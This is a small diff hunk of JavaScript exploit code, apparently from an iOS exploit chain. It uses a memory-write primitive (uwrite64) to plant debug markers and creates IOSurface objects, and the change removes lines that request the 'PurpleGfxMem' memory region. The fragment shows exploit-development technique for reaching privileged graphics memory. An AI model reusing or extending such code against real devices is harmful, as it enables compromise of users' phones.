@@ -960,9 +960,6 @@
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031650000n); // "CPM1e\0\0" — after SetValue 2
     surface = IOSurfaceCreate(dict);
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3031660000n); // "CPM1f\0\0" — after IOSurfaceCreate
-    let cfstring = create_cfstring(get_cstring("PurpleGfxMem"));
-    res = CFDictionarySetValue(dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), cfstring);
-    let surface = IOSurfaceCreate(dict);
     CFRelease(dict);
     if (surface == 0n) {
       LOG("[-] Failed to create surface!!!");
